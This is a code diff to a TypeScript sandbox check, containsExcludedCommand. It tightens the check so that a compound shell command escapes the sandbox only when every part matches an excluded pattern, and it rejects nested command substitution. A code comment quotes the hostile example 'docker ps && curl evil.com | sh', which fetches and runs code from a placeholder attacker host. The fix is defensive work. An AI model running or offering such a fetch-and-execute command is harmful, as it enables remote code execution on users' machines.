@@ -57,10 +57,9 @@ function containsExcludedCommand(command: string): boolean {
     return false
   }
 
-  // Split compound commands (e.g. "docker ps && curl evil.com") into individual
-  // subcommands and check each one against excluded patterns. This prevents a
-  // compound command from escaping the sandbox just because its first subcommand
-  // matches an excluded pattern.
+  // Every part has to match. Otherwise `docker ps && curl evil.com | sh` would
+  // leave the sandbox because of its first part. Nested commands aren't split.
+  if (/\$\(|`|[<>]\(/.test(command)) return false
   let subcommands: string[]
   try {
     subcommands = splitCommand_DEPRECATED(command)
@@ -68,8 +67,9 @@ function containsExcludedCommand(command: string): boolean {
     subcommands = [command]
   }
 
-  for (const subcommand of subcommands) {
+  return subcommands.every(subcommand => {
     const trimmed = subcommand.trim()
+    if (/^cd(\s|$)/.test(trimmed)) return subcommands.length > 1
     // Also try matching with env var prefixes and wrapper commands stripped, so
     // that `FOO=bar bazel ...` and `timeout 30 bazel ...` match `bazel:*`. Not a
     // security boundary (see NOTE at top); the &&-split above already lets
@@ -122,9 +122,8 @@ function containsExcludedCommand(command: string): boolean {
         }
       }
     }
-  }
-
-  return false
+    return false
+  })
 }
 
 export function shouldUseSandbox(input: Partial<SandboxInput>): boolean {
